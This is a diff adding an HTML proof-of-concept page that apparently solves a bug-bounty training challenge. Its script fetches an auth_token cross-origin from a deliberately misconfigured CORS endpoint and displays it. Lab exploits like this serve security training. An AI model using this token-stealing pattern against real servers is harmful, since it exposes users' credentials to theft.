@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CORS Vulnerability Exploit</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body { font-family: 'Inter', sans-serif; }
+    </style>
+</head>
+<body class="bg-gray-100 flex items-center justify-center min-h-screen p-4">
+
+    <div class="bg-white p-8 rounded-xl shadow-lg w-full max-w-xl text-center">
+        <h1 class="text-3xl font-bold mb-4 text-gray-800">CORS Vulnerability Exploit</h1>
+        <p class="text-gray-600 mb-6">
+            This is your proof of concept page. When the victim (you) presses the button, your browser will attempt to obtain the `auth_token` from the vulnerable server.
+        </p>
+
+        <button id="exploitButton" class="bg-red-500 text-white font-bold py-2 px-6 rounded-lg hover:bg-red-600 transition-colors duration-200 focus:outline-none focus:ring-2 focus:ring-red-500 focus:ring-opacity-50">
+            Obtain the Token
+        </button>
+
+        <div id="result" class="mt-6 p-4 rounded-lg font-mono text-left bg-gray-200 text-gray-800 hidden">
+            <h2 class="font-bold mb-2">Result:</h2>
+            <div id="message" class="break-all"></div>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('exploitButton').addEventListener('click', async () => {
+            const resultDiv = document.getElementById('result');
+            const messageDiv = document.getElementById('message');
+            
+            resultDiv.classList.remove('hidden');
+            messageDiv.innerHTML = 'Attempting to obtain the auth_token...';
+
+            try {
+                // The browser automatically sends the Origin header, which in a real attack
+                // would be something like 'https://bugbountytraining.com.attacker.com'
+                const response = await fetch('https://www.bugbountytraining.com/challenges/challenge-16.php');
+
+                if (response.ok) {
+                    const data = await response.json();
+                    const authToken = data.auth_token;
+
+                    messageDiv.innerHTML = `
+                        <p class="text-green-600 font-bold">SUCCESS!</p>
+                        <p>The ` + "`auth_token`" + ` has been obtained.</p>
+                        <p class="mt-2"><strong>Obtained Token:</strong> <span class="bg-gray-300 p-1 rounded-md">${authToken}</span></p>
+                    `;
+                } else {
+                    messageDiv.innerHTML = `
+                        <p class="text-red-600 font-bold">FAILURE!</p>
+                        <p>The CORS policy is likely secure, and the request was blocked by the browser.</p>
+                        <p class="mt-2">Status: ${response.status} ${response.statusText}</p>
+                    `;
+                }
+            } catch (error) {
+                messageDiv.innerHTML = `
+                    <p class="text-red-600 font-bold">ERROR!</p>
+                    <p>An unexpected error occurred. This may indicate a network issue or a strict CORS policy.</p>
+                    <p class="mt-2 text-gray-500">Error: ${error.message}</p>
+                `;
+            }
+        });
+    </script>
+</body>
+</html>
